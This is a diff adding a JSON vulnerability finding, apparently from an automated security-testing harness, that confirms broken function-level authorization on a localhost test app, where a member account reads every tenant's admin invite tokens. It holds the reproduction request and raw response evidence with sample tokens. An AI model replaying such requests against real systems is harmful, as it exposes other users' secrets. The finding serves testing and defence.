@@ -1,0 +1,17 @@
+{
+  "id": "owasp-006-finding",
+  "title": "Broken Function-Level Authorization (BFLA)",
+  "vuln_class": "other",
+  "target": "http://127.0.0.1:4006",
+  "component": "GET /api/admin/invites",
+  "severity": "medium",
+  "verdict": "confirmed",
+  "poc": {
+    "reproduction_vector": "GET http://127.0.0.1:4006/api/admin/invites with header \"Authorization: Bearer tok_mallory\" (a member, not an admin)",
+    "observed_side_effect": "BFLA CONFIRMED: member read every tenant's secret invite tokens.",
+    "tool": "single-target PoC via GuardedRunner",
+    "raw_evidence": "-- Legit admin lists invites (expected):\n{\"requestedBy\":\"admin@acme.test\",\"role\":\"admin\",\"invites\":[{\"id\":1,\"tenant\":\"globex\",\"email\":\"cfo@globex.test\",\"role\":\"admin\",\"invite_token\":\"inv_3f9c-GLOBEX-ADMIN\"},{\"id\":2,\"tenant\":\"initech\",\"email\":\"hr@initech.test\",\"role\":\"manager\",\"invite_token\":\"inv_7a21-INITECH-MGR\"}]}\n-- Attack: member Mallory calls the same admin route:\n   {\"requestedBy\":\"mallory@acme.test\",\"role\":\"member\",\"invites\":[{\"id\":1,\"tenant\":\"globex\",\"email\":\"cfo@globex.test\",\"role\":\"admin\",\"invite_token\":\"inv_3f9c-GLOBEX-ADMIN\"},{\"id\":2,\"tenant\":\"initech\",\"email\":\"hr@initech.test\",\"role\":\"manager\",\"invite_token\":\"inv_7a21-INITECH-MGR\"}]}\n>>> BFLA CONFIRMED: member read every tenant's secret invite tokens."
+  },
+  "judge_reasoning": null,
+  "created_at": "2026-11-24T00:00:00Z"
+}
